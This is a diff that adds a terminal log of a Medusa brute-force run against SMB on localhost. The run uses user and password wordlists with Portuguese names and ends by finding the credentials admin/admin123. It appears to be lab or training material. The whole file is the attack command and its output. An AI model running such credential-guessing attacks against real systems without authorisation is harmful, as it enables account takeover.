@@ -1,0 +1,10 @@
+$ medusa -h 127.0.0.1 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M smbnt -f
+Medusa v2.2 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks <jmk@foofus.net>
+
+ACCOUNT CHECK: [smbnt] Host: 127.0.0.1 (1 of 1, 0 complete) User: admin (1 of 10, 0 complete) Password: 123456 (1 of 12 complete)
+ACCOUNT CHECK: [smbnt] Host: 127.0.0.1 (1 of 1, 0 complete) User: admin (1 of 10, 0 complete) Password: 123456789 (2 of 12 complete)
+ACCOUNT CHECK: [smbnt] Host: 127.0.0.1 (1 of 1, 0 complete) User: admin (1 of 10, 0 complete) Password: password (3 of 12 complete)
+ACCOUNT CHECK: [smbnt] Host: 127.0.0.1 (1 of 1, 0 complete) User: admin (1 of 10, 0 complete) Password: senha123 (4 of 12 complete)
+ACCOUNT CHECK: [smbnt] Host: 127.0.0.1 (1 of 1, 0 complete) User: admin (1 of 10, 0 complete) Password: admin (5 of 12 complete)
+ACCOUNT CHECK: [smbnt] Host: 127.0.0.1 (1 of 1, 0 complete) User: admin (1 of 10, 0 complete) Password: admin123 (6 of 12 complete)
+ACCOUNT FOUND: [smbnt] Host: 127.0.0.1 User: admin Password: admin123 [SUCCESS (ADMIN$ - Share Unavailable)]
